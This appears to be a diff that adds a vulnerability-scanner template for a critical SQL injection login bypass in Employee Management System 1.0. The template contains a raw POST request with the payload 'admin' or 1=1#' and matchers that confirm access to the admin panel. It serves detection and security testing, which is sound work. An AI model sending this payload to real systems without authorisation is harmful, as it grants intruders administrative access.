@@ -1,0 +1,35 @@
+id: ems-sqli
+info:
+  name: Employee Management System 1.0 - SQL Injection
+  severity: critical
+  tags:
+  - ems
+  - sqli
+  - cms
+  - auth-bypass
+  - edb
+  - vuln
+requests:
+- raw:
+  - 'POST /process/aprocess.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    mailuid=admin'' or 1=1#&pwd={{rand_base(5)}}&login-submit=Login
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - Admin Panel
+    - Log Out
+    - Employee Management System
+  - type: status
+    status:
+    - 200
